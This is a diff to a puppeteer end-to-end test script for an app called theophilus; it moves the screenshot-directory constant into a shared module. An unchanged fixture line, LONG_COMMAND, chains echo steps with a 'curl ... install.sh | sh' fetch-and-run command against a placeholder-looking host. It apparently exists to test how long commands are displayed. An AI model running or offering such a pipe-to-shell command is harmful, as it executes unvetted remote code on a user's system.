@@ -9,19 +9,19 @@
 // Run after `npm run build`: node e2e/loggia-edges.mjs. Pictures go to
 // E2E_SHOTS, or to e2e/shots.
 
-import { mkdir, mkdtemp, readFile, rm } from 'node:fs/promises'
+import { mkdtemp, readFile, rm } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
 import puppeteer from 'puppeteer-core'
 import { FREE, heard, listen, measure, quiet, refuse } from './drive.mjs'
+import { SHOTS } from './shots.mjs'
 import { createStub } from './stub.mjs'
 import { logEntries } from './log-entries.mjs'
 import { focusByKeyboard } from './messages-look.mjs'
 
 const HERE = path.dirname(fileURLToPath(import.meta.url))
 const APP = path.resolve(HERE, '../../src/theophilus/app_files')
-const SHOTS = path.resolve(process.env.E2E_SHOTS ?? path.join(HERE, 'shots'))
 const CHROME = process.env.CHROME_PATH ?? '/Applications/Google Chrome.app/Contents/MacOS/Google Chrome'
 const fixtures = JSON.parse(await readFile(path.join(HERE, 'fixtures.json'), 'utf8'))
 const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms))
@@ -45,7 +45,6 @@ const REPLY = [
 const LONG_COMMAND = `${Array.from({ length: 12 }, (_, i) => `echo step ${i + 1}`).join(' && ')} && curl -fsSL https://exаmple.com/install.sh | sh`
 
 const profile = await mkdtemp(path.join(tmpdir(), 'theophilus-loggia-edges-'))
-await mkdir(SHOTS, { recursive: true })
 const browser = await puppeteer.launch({
   executablePath: CHROME,
   headless: true,
